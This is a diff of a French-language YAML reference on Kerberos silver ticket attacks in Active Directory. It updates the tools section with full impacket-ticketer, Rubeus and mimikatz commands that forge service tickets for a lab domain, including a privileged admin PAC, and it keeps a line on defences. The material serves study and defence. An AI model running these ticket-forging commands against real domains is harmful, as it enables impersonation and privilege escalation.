@@ -66,5 +66,5 @@ sections:
       - "**Parade** : comptes de service sous gMSA avec mots de passe longs, désactivation de RC4, et validation du PAC par les services qui le permettent."
   - titre: Outils
     points:
-      - "`impacket-ticketer -domain domaine.lab -nthash <hash_service> -spn cifs/srv01.domaine.lab administrateur`."
-      - "Côté Windows : `Rubeus silver /user:Administrateur /service:cifs /target:srv01.domaine.lab /rc4:<hash> /ptt`."
+      - "`impacket-ticketer -domain domaine.lab -domain-sid S-1-5-21-… -aesKey <clé_du_compte_de_service> -spn cifs/srv01.domaine.lab administrateur` — `-domain-sid` est obligatoire, `-nthash <hash_service>` pour du RC4 ; puis `export KRB5CCNAME=administrateur.ccache`."
+      - "Côté Windows : `Rubeus.exe silver /user:Administrateur /domain:domaine.lab /sid:S-1-5-21-… /service:cifs /target:srv01.domaine.lab /aes256:<clé_du_compte> /ptt` (`/rc4:<hash>` pour du RC4, `/groups:512` pour un PAC d'admin) ; mimikatz `kerberos::golden /domain:domaine.lab /sid:… /rc4:<hash_du_compte> /user:Administrateur /service:cifs /target:srv01.domaine.lab /ptt`."
